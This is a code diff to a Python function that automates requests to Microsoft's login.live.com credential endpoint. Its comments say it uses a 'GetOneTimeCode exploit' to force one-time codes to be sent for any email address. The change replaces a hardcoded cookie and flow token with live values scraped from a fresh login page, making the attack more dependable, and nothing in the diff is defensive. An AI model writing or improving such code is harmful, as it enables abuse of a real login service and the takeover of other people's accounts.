@@ -1,4 +1,4 @@
-from securing.utils.cookies.get_livedata import livedata
+from securing.utils.cookies.get_livedata import livedata, livedata_with_mspok
 import json
 import logging
 
@@ -10,13 +10,19 @@ log = logging.getLogger(__name__)
 async def send_auth(session: httpx.AsyncClient, email: str, proof: str = None) -> dict | None:
     # GetCredential no longer forces OTPs
     # Uses a GetOneTimeCode exploit to force it
+    # Fetch a fresh login page first so the session jar holds a fresh MSPOK
+    # cookie and we can send the live PPFT as flowToken instead of hardcoded values.
+    live, mspok = await livedata_with_mspok(session)
+    if not mspok:
+        log.warning("send_auth: proceeding without MSPOK for %s", email)
+    flow_token = live["ppft"]
+
     send_auth = await session.post(
         url="https://login.live.com/GetCredentialType.srf",
         headers={
             "Accept": "application/json",
             "Accept-Encoding": "gzip, deflate, br, zstd",
             "Content-Type": "application/json; charset=utf-8",
-            "Cookie": "MSPOK=$uuid-899fc7db-4aba-4e53-b33b-7b3268c26691",
             "Referer": "https://login.live.com/",
             "hpgact": "0",
             "hpgid": "33",
@@ -25,7 +31,7 @@ async def send_auth(session: httpx.AsyncClient, email: str, proof: str = None) -
             "checkPhones": True,
             "country": "",
             "federationFlags": 3,
-            "flowToken": "-DgAlkPotvHRxxasQViSq!n6!RCUSpfUm9bdVClpM6KR98HGq7plohQHfFANfGn4P7PN2GnUuAtn6Nu3dwU!Tisic5PrgO7w8Rn*LCKKQhcTDUPMM2QJJdjr4QkcdUXmPnuK!JOqW7GdIx3*icazjg5ZaS8w1ily5GLFRwdvobIOBDZP11n4dWICmPafkNpj5fKAMg3!ZY2EhKB7pVJ8ir4A$",
+            "flowToken": flow_token,
             "forceotclogin": False,
             "isCookieBannerShown": True,
             "isExternalFederationDisallowed": True,
